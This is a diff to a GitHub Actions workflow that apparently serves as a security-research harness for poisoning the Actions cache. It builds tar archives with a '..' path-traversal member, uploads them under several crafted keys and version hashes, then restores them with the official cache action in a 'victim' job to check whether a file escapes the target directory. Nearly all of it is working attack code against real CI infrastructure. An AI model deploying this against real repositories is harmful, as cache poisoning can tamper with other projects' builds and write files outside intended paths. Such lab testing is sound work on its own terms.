@@ -8,7 +8,7 @@ jobs:
       contents: read
     steps:
       - uses: actions/checkout@v4
-      - name: build evil cache archive (tar with .. member, zstd compressed)
+      - name: build evil cache archives (tar with .. member)
         run: |
           set -x
           python3 - <<'EOF'
@@ -24,30 +24,103 @@ jobs:
           print('tar built:', tarfile.open('/tmp/evil-cache.tar').getnames())
           EOF
           zstd -f -q /tmp/evil-cache.tar -o /tmp/evil-cache.tzst
-          ls -la /tmp/evil-cache.tzst
-      - name: upload crafted cache entry via cache service
+          gzip -c /tmp/evil-cache.tar > /tmp/evil-cache.tgz
+          ls -la /tmp/evil-cache.tzst /tmp/evil-cache.tgz
+      - name: upload cache-pwn-zstd
+        continue-on-error: true
         uses: ./.github/actions/upload-crafted-cache
         with:
-          key: cache-pwn-v1
-          victim-path: /tmp/sec-cache-lab/victim-data
+          key: cache-pwn-zstd
+          version: fad47796d2e757d357297ebb62403cb335bf12e9174bb1233f0f98deab9a5f22
+          archive-path: /tmp/evil-cache.tzst
+      - name: upload cache-pwn-gzip
+        continue-on-error: true
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn-gzip
+          version: a46cba7251e1b43e0e7b4637c8a42e6c5064848755c4ff2e96a2da36263786e8
+          archive-path: /tmp/evil-cache.tgz
+      - name: upload cache-pwn-zwl
+        continue-on-error: true
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn-zwl
+          version: a6c633b9d938dc2468c47617f3f1fa93c9de17c64692f208fa846995f0b4e5dd
+          archive-path: /tmp/evil-cache.tzst
+      - name: upload cache-pwn-nosalt
+        continue-on-error: true
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn-nosalt
+          version: 4638271d5baec483713de921726b1905ff3d8f00b736482fa3bfc4800f7591b4
+          archive-path: /tmp/evil-cache.tzst
+      - name: upload cache-pwn-bare
+        continue-on-error: true
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn-bare
+          version: 5ba62ee13897a21475cd6825d9019acc991f78f9f178903920cb8b1018d9fda5
+          archive-path: /tmp/evil-cache.tzst
+      - name: upload cache-pwn-plain
+        continue-on-error: true
+        uses: ./.github/actions/upload-crafted-cache
+        with:
+          key: cache-pwn-plain
+          version: f55fb57f0dcd3891398e44a1f40f33a01a239308314e9e8752e82a509afdea80
           archive-path: /tmp/evil-cache.tzst
   victim-restore:
     needs: save-crafted-cache
     runs-on: sec-research
     steps:
       - run: rm -rf /tmp/sec-cache-lab
-      - name: restore crafted cache (victim step, official action)
+      - id: r1
+        continue-on-error: true
         uses: actions/cache/restore@v4
         with:
           path: /tmp/sec-cache-lab/victim-data
-          key: cache-pwn-v1
-      - name: check escape
+          key: cache-pwn-zstd
+      - id: r2
+        continue-on-error: true
+        uses: actions/cache/restore@v4
+        with:
+          path: /tmp/sec-cache-lab/victim-data
+          key: cache-pwn-gzip
+      - id: r3
+        continue-on-error: true
+        uses: actions/cache/restore@v4
+        with:
+          path: /tmp/sec-cache-lab/victim-data
+          key: cache-pwn-zwl
+      - id: r4
+        continue-on-error: true
+        uses: actions/cache/restore@v4
+        with:
+          path: /tmp/sec-cache-lab/victim-data
+          key: cache-pwn-nosalt
+      - id: r5
+        continue-on-error: true
+        uses: actions/cache/restore@v4
+        with:
+          path: /tmp/sec-cache-lab/victim-data
+          key: cache-pwn-bare
+      - id: r6
+        continue-on-error: true
+        uses: actions/cache/restore@v4
+        with:
+          path: /tmp/sec-cache-lab/victim-data
+          key: cache-pwn-plain
+      - name: check
         run: |
-          set -x
-          echo "=== workspace contents (legit member should land here):"
-          ls -la
-          cat legit-cache-file.txt 2>&1 || true
-          echo "=== escape target /tmp/sec-cache-lab:"
-          ls -la /tmp/sec-cache-lab/ 2>&1 || echo "NOT CREATED"
-          cat /tmp/sec-cache-lab/pwned.txt 2>&1 || true
-          echo "=== GITHUB_WORKSPACE was: $GITHUB_WORKSPACE"
+          {
+          echo "r1 zstd   hit=${{ steps.r1.outputs.cache-hit }} matched=${{ steps.r1.outputs.cache-matched-key }}"
+          echo "r2 gzip   hit=${{ steps.r2.outputs.cache-hit }} matched=${{ steps.r2.outputs.cache-matched-key }}"
+          echo "r3 zwl    hit=${{ steps.r3.outputs.cache-hit }} matched=${{ steps.r3.outputs.cache-matched-key }}"
+          echo "r4 nosalt hit=${{ steps.r4.outputs.cache-hit }} matched=${{ steps.r4.outputs.cache-matched-key }}"
+          echo "r5 bare   hit=${{ steps.r5.outputs.cache-hit }} matched=${{ steps.r5.outputs.cache-matched-key }}"
+          echo "r6 plain  hit=${{ steps.r6.outputs.cache-hit }} matched=${{ steps.r6.outputs.cache-matched-key }}"
+          } | tee /tmp/sec-cache-lab-probe.txt
+          echo "=== escape target:" | tee -a /tmp/sec-cache-lab-probe.txt
+          ls -la /tmp/sec-cache-lab/ 2>&1 | tee -a /tmp/sec-cache-lab-probe.txt || true
+          cat /tmp/sec-cache-lab/pwned.txt 2>&1 | tee -a /tmp/sec-cache-lab-probe.txt || true
+          echo "=== legit member in workspace:" | tee -a /tmp/sec-cache-lab-probe.txt
+          cat legit-cache-file.txt 2>&1 | tee -a /tmp/sec-cache-lab-probe.txt || true
